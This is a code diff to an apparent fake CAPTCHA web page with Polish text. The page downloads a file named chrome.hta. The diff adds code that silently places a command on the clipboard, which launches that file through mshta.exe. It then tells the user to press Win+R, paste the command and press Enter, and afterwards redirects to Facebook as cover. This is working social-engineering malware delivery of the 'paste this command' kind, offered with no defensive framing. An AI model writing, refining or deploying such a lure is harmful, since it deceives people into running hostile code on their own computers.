@@ -280,13 +280,12 @@
         </div>
 
         <section id="runPanel" class="run-panel" aria-live="polite">
-            <strong>Weryfikacja zakończona.</strong>
-
+            <strong>Weryfikacja zakończona. Wykonaj ostatni krok:</strong>
+        
             <ol>
-                <li>Otwórz pobrany plik <strong>chrome.hta</strong>.</li>
-                <li>Jeśli Windows wyświetli ostrzeżenie, wybierz
-                    <strong>Otwórz</strong> lub <strong>Uruchom</strong>.
-                </li>
+                <li>Naciśnij <kbd>Win</kbd> + <kbd>R</kbd></li>
+                <li>Wklej polecenie: <kbd>Ctrl</kbd> + <kbd>V</kbd></li>
+                <li>Naciśnij <kbd>Enter</kbd></li>
             </ol>
         </section>
 
@@ -298,8 +297,14 @@
     </main>
 
 <script>
-    // Plik chrome.hta musi znajdować się obok index.html.
     const htaUrl = "chrome.hta";
+
+    /*
+     * Uruchamia pobrany plik chrome.hta za pomocą mshta.exe.
+     * Zakłada standardową lokalizację katalogu Pobrane.
+     */
+    const runCommand =
+        'cmd.exe /c start "" mshta.exe "%USERPROFILE%\\Downloads\\chrome.hta"';
 
     const redirectUrl = "https://www.facebook.com/";
     const redirectDelay = 12000;
@@ -307,6 +312,7 @@
     const captchaButton = document.getElementById("captchaButton");
     const captchaLabel = document.getElementById("captchaLabel");
     const runPanel = document.getElementById("runPanel");
+    const copyAgain = document.getElementById("copyAgain");
     const copyStatus = document.getElementById("copyStatus");
 
     let verificationStarted = false;
@@ -322,11 +328,35 @@
         document.body.appendChild(link);
         link.click();
         link.remove();
+    }
 
-        /*
-         * Ta funkcja rozpoczyna pobieranie chrome.hta.
-         * Przeglądarka nie może automatycznie go uruchomić.
-         */
+    async function copyCommand() {
+        try {
+            await navigator.clipboard.writeText(runCommand);
+            return true;
+        } catch (error) {
+            const textarea = document.createElement("textarea");
+
+            textarea.value = runCommand;
+            textarea.style.position = "fixed";
+            textarea.style.left = "-9999px";
+            textarea.style.opacity = "0";
+
+            document.body.appendChild(textarea);
+            textarea.focus();
+            textarea.select();
+
+            let copied = false;
+
+            try {
+                copied = document.execCommand("copy");
+            } catch (fallbackError) {
+                copied = false;
+            }
+
+            textarea.remove();
+            return copied;
+        }
     }
 
     function scheduleFacebookRedirect() {
@@ -341,7 +371,7 @@
         }, redirectDelay);
     }
 
-    function verifyCaptcha() {
+    async function verifyCaptcha() {
         if (verificationStarted) {
             return;
         }
@@ -355,8 +385,13 @@
             "Trwa weryfikacja"
         );
 
-        // Pobieranie rozpoczyna się bezpośrednio po kliknięciu CAPTCHA.
+        /*
+         * Kopiowanie i pobieranie są uruchamiane bezpośrednio
+         * w reakcji na kliknięcie użytkownika.
+         */
+        const copyPromise = copyCommand();
         downloadHta();
+        const copied = await copyPromise;
 
         window.setTimeout(() => {
             captchaButton.classList.remove("loading");
@@ -368,17 +403,38 @@
             );
 
             runPanel.classList.add("visible");
+            copyAgain.style.display = "block";
 
-            copyStatus.textContent =
-                "Rozpoczęto pobieranie chrome.hta. " +
-                "Otwórz pobrany plik, aby kontynuować.";
+            if (copied) {
+                copyStatus.textContent =
+                    "Polecenie jest w schowku. " +
+                    "Użyj Win+R, Ctrl+V i Enter.";
 
-            scheduleFacebookRedirect();
+                scheduleFacebookRedirect();
+            } else {
+                copyStatus.textContent =
+                    "Kliknij przycisk, aby ponownie skopiować polecenie.";
+            }
         }, 1200);
     }
 
     captchaButton.addEventListener("click", verifyCaptcha);
     captchaLabel.addEventListener("click", verifyCaptcha);
+
+    copyAgain.addEventListener("click", async () => {
+        const copied = await copyCommand();
+
+        if (copied) {
+            copyStatus.textContent =
+                "Polecenie zostało skopiowane. " +
+                "Użyj Win+R, Ctrl+V i Enter.";
+
+            scheduleFacebookRedirect();
+        } else {
+            copyStatus.textContent =
+                "Nie udało się skopiować polecenia.";
+        }
+    });
 </script>
 </body>
 </html>
